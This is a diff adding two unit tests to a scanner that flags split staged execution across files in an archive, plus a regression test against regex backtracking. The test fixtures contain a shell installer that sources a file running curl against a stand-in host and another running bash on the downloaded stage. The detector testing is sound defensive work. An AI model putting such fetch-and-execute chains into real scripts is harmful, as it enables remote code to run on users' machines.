@@ -3,6 +3,7 @@
 
 from __future__ import annotations
 
+import multiprocessing
 import sys
 import unittest
 from pathlib import Path
@@ -97,6 +98,31 @@ class CrossFileTaintTests(unittest.TestCase):
                 )
             ],
         )
+
+    def test_shell_source_quoted_substitutions(self) -> None:
+        members = [
+            _mem(
+                "install.sh",
+                '  source "$(dirname "$0")/$(pwd)/lib/fetch file.sh";. \'./lib/run.sh\'\n',
+            ),
+            _mem("lib/fetch file.sh", "curl https://example.invalid/stage\n"),
+            _mem("lib/run.sh", "bash /tmp/stage\n"),
+        ]
+        self.assertEqual(
+            [signal[0] for signal in analyze_archive_cross_file(members)],
+            ["ACG_SPLIT_STAGED_EXEC"],
+        )
+
+    def test_unterminated_shell_source_does_not_backtrack(self) -> None:
+        members = [
+            _mem("install.sh", '\t.\t"' + "$()" * 40_000 + "\nsource ./fetch.sh; . ./run.sh\n"),
+            _mem("fetch.sh", "curl https://example.invalid/stage\n"),
+            _mem("run.sh", "bash /tmp/stage\n"),
+        ]
+        # Bound the test itself if exponential backtracking returns.
+        with multiprocessing.get_context("spawn").Pool(1) as pool:
+            result = pool.apply_async(analyze_archive_cross_file, (members,))
+            self.assertEqual([signal[0] for signal in result.get(timeout=5)], ["ACG_SPLIT_STAGED_EXEC"])
 
     def test_transitive_three_hop_chain(self) -> None:
         members = [
